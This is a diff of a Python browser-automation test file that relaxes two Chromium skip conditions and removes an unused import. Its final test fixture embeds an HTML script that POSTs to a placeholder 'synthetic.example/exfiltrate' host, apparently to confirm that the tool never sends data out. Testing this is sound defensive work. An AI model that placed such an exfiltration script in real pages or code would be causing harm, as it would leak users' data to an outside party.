@@ -1,5 +1,4 @@
-﻿import asyncio
-import os
+import asyncio
 import shutil
 from uuid import uuid4
 
@@ -60,7 +59,7 @@ def test_browser_robots_and_redirect_fail_closed(monkeypatch):
         browser.inspection_url("https://www.linkedin.com/jobs/123")
 
 
-@pytest.mark.skipif(not shutil.which("chromium") or not os.environ.get("DISPLAY"), reason="Requires visible Chromium")
+@pytest.mark.skipif(not shutil.which("chromium"), reason="Requires Chromium")
 def test_browser_inspects_real_dom_and_preserves_application(tmp_path, monkeypatch):
     async def exercise():
         app, _, _ = make_app(tmp_path)
@@ -174,7 +173,7 @@ def test_browser_adapters_challenges_and_generic_fallback():
 
     asyncio.run(exercise())
 
-@pytest.mark.skipif(not shutil.which("chromium") or not os.environ.get("DISPLAY"), reason="Requires visible Chromium")
+@pytest.mark.skipif(not shutil.which("chromium"), reason="Requires Chromium")
 def test_filled_preview_uses_confirmed_data_and_never_dispatches(tmp_path, monkeypatch):
     source = b"""
     <script>fetch("https://synthetic.example/exfiltrate", {method:"POST"})</script>
